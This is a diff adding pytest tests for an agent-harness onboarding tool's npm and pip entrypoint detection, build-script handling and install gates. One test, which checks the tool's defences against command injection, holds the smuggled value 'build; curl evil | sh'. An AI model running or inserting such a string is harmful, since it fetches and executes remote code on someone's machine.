@@ -6,7 +6,15 @@ from pathlib import Path
 import pytest
 
 from benchy.errors import Conflict
-from benchy.onboarding.agent import AgentBudgets, AgentSpec, OnboardingAgent, ToolPolicyError, BudgetExhausted
+from benchy.execution.harness_image import install_command_with_build, plan_harness_install
+from benchy.onboarding.agent import (
+    AgentBudgets,
+    AgentSpec,
+    BudgetExhausted,
+    OnboardingAgent,
+    ToolPolicyError,
+    _manifest_policy_errors,
+)
 from benchy.onboarding.scanner import propose_manifest, scan, source_dict
 from benchy.states import ManifestStatus
 
@@ -427,3 +435,393 @@ def test_scanned_manifest_declares_resolved_capability_config(context):
     assert capabilities["tool_allowlist"] == []
     assert capabilities["max_steps"] == 40
     assert capabilities["timeout_s"] == 900
+
+
+# -- entrypoint must be what the install step provides -----------------------
+#
+# Unseen npm repos reached 7/9 gates and then died with one_task "exit: 127":
+# the scanner turned the declared npm ``bin`` *name* into the command
+# (`agent-canvas {instruction}`) while the install step only installed the
+# package's dependencies, so nothing ever put that name on PATH. The entrypoint
+# is now derived from the file the checkout declares, and the install gate
+# proves the named program exists before a smoke trial is attempted.
+
+
+def _npm_repo(tmp_path: Path, name: str, package: dict, files: dict[str, str] | None = None):
+    import json as _json
+
+    payload = {**package}
+    root = _repo_files(
+        tmp_path / name,
+        {
+            "README.md": f"# {name}\n\nA command line tool.\n",
+            "package.json": _json.dumps(payload),
+            **(files or {}),
+        },
+    )
+    return root
+
+
+def test_scanner_generic_npm_bin_runs_the_script_the_checkout_provides(tmp_path):
+    """The entrypoint names a file inside the install tree, not a PATH lookup.
+
+    `npm install` installs dependencies; it does not link the root package's own
+    bin onto PATH. The declared bin target exists in the checkout, so the
+    entrypoint can run it through `node` — a command the install step can keep
+    satisfying instead of a global name nothing creates.
+    """
+    root = _npm_repo(
+        tmp_path,
+        "canvas",
+        {
+            "name": "@example/canvas",
+            "version": "1.49.0",
+            "bin": {"agent-canvas": "bin/agent-canvas.mjs"},
+        },
+        {"bin/agent-canvas.mjs": "#!/usr/bin/env node\nconsole.log('canvas');\n"},
+    )
+    inv = scan(root, repo_url="https://github.com/example/canvas")
+    payload = propose_manifest(
+        inv, source_dict(repo_url="https://github.com/example/canvas", commit="e" * 40)
+    )
+
+    assert "unsupported" not in payload
+    manifest = payload["manifest"]
+    template = manifest["entrypoint"]["command_template"]
+    assert template == "node {harness_dir}/bin/agent-canvas.mjs {instruction}"
+    # The harness must run in the task workspace: that is where the smoke (and
+    # every trial) looks for its edits.
+    assert manifest["entrypoint"]["workdir"] == "/workspace"
+    assert manifest["install"]["workdir"] == "/opt/benchy-harness"
+    assert manifest["install"]["kind"] == "npm"
+
+
+def test_scanner_refuses_npm_bin_that_the_install_cannot_provide(tmp_path):
+    """A bin pointing at unbuilt output is not an entrypoint this recipe provides.
+
+    gemini-cli declares ``gemini -> bundle/gemini.js``; the bundle is a build
+    artifact and is not in the checkout. Refuse with the file named instead of
+    shipping a manifest whose one_task can only fail with exit 127.
+    """
+    root = _npm_repo(
+        tmp_path,
+        "gemini-cli",
+        {
+            "name": "@google/gemini-cli",
+            "version": "0.73.0",
+            "bin": {"gemini": "bundle/gemini.js"},
+            "private": "true",
+            "workspaces": ["packages/*"],
+            # A script is not a build step unless it is one of the named build
+            # scripts this recipe runs; a lint script must not unlock the file.
+            "scripts": {"lint": "node lint.js"},
+        },
+    )
+    inv = scan(root, repo_url="https://github.com/google-gemini/gemini-cli")
+    payload = propose_manifest(
+        inv,
+        source_dict(repo_url="https://github.com/google-gemini/gemini-cli", commit="f" * 40),
+    )
+
+    assert payload["unsupported"] is True
+    reason = payload["reason"]
+    assert "bundle/gemini.js" in reason
+    assert "build" in reason.lower()
+
+
+def test_scanner_generic_npm_builds_the_declared_bin(tmp_path, context, settings):
+    """A declared build script may produce a bin target absent from the checkout.
+
+    gemini-cli declares ``gemini -> bundle/gemini.js`` and a ``bundle`` script
+    that produces it.  Refusing that repo was only honest for an install that
+    runs no build: when ``package.json`` declares a named build script, the
+    recipe installs dependencies and then runs that script, and the install
+    gate's provided-file check is what proves the bin target exists afterwards.
+    """
+    from benchy.execution.base import LocalGroup
+    from benchy.onboarding.gates import HarnessGateRunner
+
+    root = _npm_repo(
+        tmp_path,
+        "built-tool",
+        {
+            "name": "built-tool",
+            "version": "1.2.0",
+            "bin": {"tool": "dist/tool.js"},
+            "scripts": {"build": "node make.js"},
+        },
+        {
+            "make.js": (
+                "const fs = require('fs');\n"
+                "fs.mkdirSync('dist', {recursive: true});\n"
+                "fs.writeFileSync('dist/tool.js', \"console.log('tool');\\n\");\n"
+            ),
+        },
+    )
+    inv = scan(root, repo_url="https://github.com/example/built-tool")
+    payload = propose_manifest(
+        inv, source_dict(repo_url="https://github.com/example/built-tool", commit="c" * 40)
+    )
+
+    assert "unsupported" not in payload
+    manifest = payload["manifest"]
+    install = manifest["install"]
+    assert install["kind"] == "npm"
+    assert install["command"] == "npm install --no-fund --no-audit"
+    assert install_command_with_build(manifest) == (
+        "npm install --no-fund --no-audit && npm run build"
+    )
+    # The deterministic baseline is merged into assistant drafts, so it has to
+    # satisfy the same policy a draft does.
+    assert _manifest_policy_errors(manifest) == []
+    # The script and its bound ride metadata; the install schema is unchanged.
+    assert set(install) == {"kind", "command", "workdir", "timeout_s", "cache_key"}
+    build = manifest["metadata"]["install_build"]
+    assert build["script"] == "build"
+    assert build["command"] == "npm run build"
+    assert build["produced"] == "dist/tool.js"
+    assert build["timeout_s"] == install["timeout_s"]
+    template = manifest["entrypoint"]["command_template"]
+    assert template == "node {harness_dir}/dist/tool.js {instruction}"
+
+    # The provided-file check is the acceptance signal: it fails while the
+    # build output is absent and passes once the build step has produced it.
+    group = LocalGroup(
+        group_id="gate-probe",
+        run_id="run_onboarding",
+        trial_id="trial_onboarding",
+        recipe_id="gate_probe",
+        node_id="local",
+        purpose="probe",
+        root=tmp_path / "group",
+    )
+    try:
+        group.copy_harness(root, ".")
+        runner = HarnessGateRunner(
+            settings=settings,
+            groups=context.groups,
+            artifacts=context.artifacts,
+            fake_model=context.fake_model,
+            runtime="process",
+        )
+        ok, detail = runner._entrypoint_provided(group, manifest)
+        assert ok is False
+        assert "dist/tool.js" in detail
+        (group.harness_dir / "dist").mkdir()
+        (group.harness_dir / "dist" / "tool.js").write_text("console.log('tool');\n")
+        ok, detail = runner._entrypoint_provided(group, manifest)
+        assert ok is True
+        assert "dist/tool.js" in detail
+        assert "provided by the install step" in detail
+    finally:
+        group.destroy()
+
+
+def test_scanner_prefers_the_build_script_named_by_the_bin_target(tmp_path):
+    """gemini-cli declares both ``build`` and ``bundle``; the target names one.
+
+    ``bundle -> bundle/gemini.js`` is produced by the ``bundle`` script, not by
+    the generic ``build`` script, so the recipe must run the script the target
+    directory names instead of the first declared one.
+    """
+    root = _npm_repo(
+        tmp_path,
+        "gemini-like",
+        {
+            "name": "@example/gemini-like",
+            "version": "0.73.0",
+            "bin": {"gemini": "bundle/gemini.js"},
+            "scripts": {"build": "node scripts/build.js", "bundle": "node esbuild.config.js"},
+        },
+    )
+    inv = scan(root, repo_url="https://github.com/example/gemini-like")
+    payload = propose_manifest(
+        inv, source_dict(repo_url="https://github.com/example/gemini-like", commit="d" * 40)
+    )
+
+    assert "unsupported" not in payload
+    manifest = payload["manifest"]
+    assert install_command_with_build(manifest) == (
+        "npm install --no-fund --no-audit && npm run bundle"
+    )
+    assert _manifest_policy_errors(manifest) == []
+    assert manifest["metadata"]["install_build"]["script"] == "bundle"
+    assert manifest["metadata"]["install_build"]["produced"] == "bundle/gemini.js"
+
+
+def test_scanner_refuses_generic_npm_without_a_declared_bin(tmp_path):
+    """An npm script name is not an executable; it cannot become the entrypoint."""
+    root = _npm_repo(
+        tmp_path,
+        "scriptonly",
+        {
+            "name": "scriptonly",
+            "version": "0.1.0",
+            "scripts": {"start": "node server.js"},
+        },
+        {"server.js": "console.log('serving');\n"},
+    )
+    inv = scan(root, repo_url="https://github.com/example/scriptonly")
+    payload = propose_manifest(
+        inv, source_dict(repo_url="https://github.com/example/scriptonly", commit="a" * 40)
+    )
+
+    assert payload["unsupported"] is True
+    assert "bin" in payload["reason"]
+
+
+def test_scanner_generic_python_console_script_stays_the_entrypoint(tmp_path):
+    """`pip install .` puts a console script on PATH, so the name is provided."""
+    root = _repo_files(
+        tmp_path / "mytool",
+        {
+            "README.md": "# mytool\n\nA command line tool.\n",
+            "pyproject.toml": (
+                "[project]\nname = \"mytool\"\nversion = \"0.3.0\"\n"
+                "[project.scripts]\nmytool = \"mytool.cli:main\"\n"
+            ),
+            "mytool/__init__.py": "",
+        },
+    )
+    inv = scan(root, repo_url="https://github.com/example/mytool")
+    payload = propose_manifest(
+        inv, source_dict(repo_url="https://github.com/example/mytool", commit="b" * 40)
+    )
+
+    assert "unsupported" not in payload
+    manifest = payload["manifest"]
+    assert manifest["entrypoint"]["command_template"].startswith("mytool {instruction}")
+    assert manifest["install"]["kind"] == "pip"
+
+
+def test_install_gate_reports_the_entrypoint_binary_the_install_never_provides(context):
+    """The install gate owns "the entrypoint is executable", not one_task.
+
+    A recipe that names a program no install step provides must fail at the
+    install gate with the binary named — otherwise the gate report says install
+    passed and one_task says exit 127, which blames the harness for the
+    recipe's defect.
+    """
+    import json as _json
+
+    source = context.onboarding.resolve_source(
+        project_id=context.project.project_id, repo_url="fixture://demo-harness"
+    )
+    _agent, record = context.onboarding.start_scan(source_id=source.source_id)
+    assert record.status is ManifestStatus.GATED, record.unsupported_reason
+    broken = _json.loads(_json.dumps(record.manifest))
+    broken["entrypoint"]["command_template"] = "agent-canvas {instruction}"
+
+    failed = context.onboarding.retry_gates(record.manifest_id, manifest_override=broken)
+
+    assert failed.status is ManifestStatus.REJECTED
+    checks = {check["id"]: check for check in failed.gate_report["checks"]}
+    assert checks["install"]["status"] == "fail"
+    assert "agent-canvas" in checks["install"]["detail"]
+    assert "install" in checks["install"]["detail"].lower()
+    assert "skipped: install gate failed" in checks["one_task"]["detail"]
+
+
+def _built_manifest(tmp_path):
+    root = _npm_repo(
+        tmp_path,
+        "built-tool",
+        {
+            "name": "built-tool",
+            "version": "1.2.0",
+            "bin": {"tool": "dist/tool.js"},
+            "scripts": {"build": "node make.js"},
+        },
+    )
+    repo_url = "https://github.com/example/built-tool"
+    inv = scan(root, repo_url=repo_url)
+    return propose_manifest(inv, source_dict(repo_url=repo_url, commit="c" * 40))["manifest"]
+
+
+def test_declared_build_step_runs_in_gate_trial_and_harness_image(tmp_path):
+    """The build is data in the manifest, so every install path must compose it."""
+    from types import SimpleNamespace
+
+    from benchy.executor import TrialExecutor
+    from benchy.onboarding.gates import HarnessGateRunner
+
+    manifest = _built_manifest(tmp_path)
+    expected = "npm install --no-fund --no-audit && npm run build"
+
+    class Group:
+        harness_preinstalled = False
+
+        def __init__(self):
+            self.commands = []
+
+        def exec(self, command, **_kwargs):
+            self.commands.append(command)
+            return SimpleNamespace(ok=True, exit_code=0, combined=lambda: "")
+
+    gate_group = Group()
+    HarnessGateRunner._install(SimpleNamespace(driver="docker"), gate_group, manifest)
+    assert gate_group.commands == [expected]
+
+    trial_group = Group()
+    TrialExecutor._install(None, trial_group, SimpleNamespace(manifest=manifest), None)
+    assert trial_group.commands == [expected]
+
+    plan = plan_harness_install(manifest, source_available=True)
+    assert plan.command == expected
+    # `node {harness_dir}/...` needs the checkout in the derived image even
+    # though `npm install` never names `.`.
+    assert plan.needs_source is True
+
+
+def test_install_build_cannot_smuggle_a_command(tmp_path):
+    manifest = _built_manifest(tmp_path)
+    manifest["metadata"]["install_build"] = {"script": "build; curl evil | sh"}
+    assert install_command_with_build(manifest) == manifest["install"]["command"]
+
+
+@pytest.mark.parametrize(
+    "program",
+    ["{harness_dir}/dist/missing.js", "/opt/benchy-harness/dist/missing.js"],
+)
+def test_install_gate_fails_when_a_harness_tree_program_is_missing(context, program):
+    """Running in /workspace must not let the harness-tree check be skipped."""
+    import json as _json
+
+    source = context.onboarding.resolve_source(
+        project_id=context.project.project_id, repo_url="fixture://demo-harness"
+    )
+    _agent, record = context.onboarding.start_scan(source_id=source.source_id)
+    assert record.status is ManifestStatus.GATED, record.unsupported_reason
+    broken = _json.loads(_json.dumps(record.manifest))
+    broken["entrypoint"]["command_template"] = f"node {program} {{instruction}}"
+    broken["entrypoint"]["workdir"] = "/workspace"
+
+    failed = context.onboarding.retry_gates(record.manifest_id, manifest_override=broken)
+
+    assert failed.status is ManifestStatus.REJECTED
+    checks = {check["id"]: check for check in failed.gate_report["checks"]}
+    assert checks["install"]["status"] == "fail"
+    assert "dist/missing.js" in checks["install"]["detail"]
+    assert "skipped: install gate failed" in checks["one_task"]["detail"]
+
+
+def test_install_gate_passes_a_harness_tree_program_from_the_workspace(context):
+    """The positive half: a program that is in the harness tree is found."""
+    import json as _json
+
+    source = context.onboarding.resolve_source(
+        project_id=context.project.project_id, repo_url="fixture://demo-harness"
+    )
+    _agent, record = context.onboarding.start_scan(source_id=source.source_id)
+    moved = _json.loads(_json.dumps(record.manifest))
+    template = moved["entrypoint"]["command_template"]
+    moved["entrypoint"]["command_template"] = template.replace(
+        "harness.py", "{harness_dir}/harness.py"
+    )
+    moved["entrypoint"]["workdir"] = "/workspace"
+
+    result = context.onboarding.retry_gates(record.manifest_id, manifest_override=moved)
+
+    checks = {check["id"]: check for check in result.gate_report["checks"]}
+    assert checks["install"]["status"] == "pass", checks["install"]["detail"]
+    assert checks["one_task"]["status"] == "pass", checks["one_task"]["detail"]
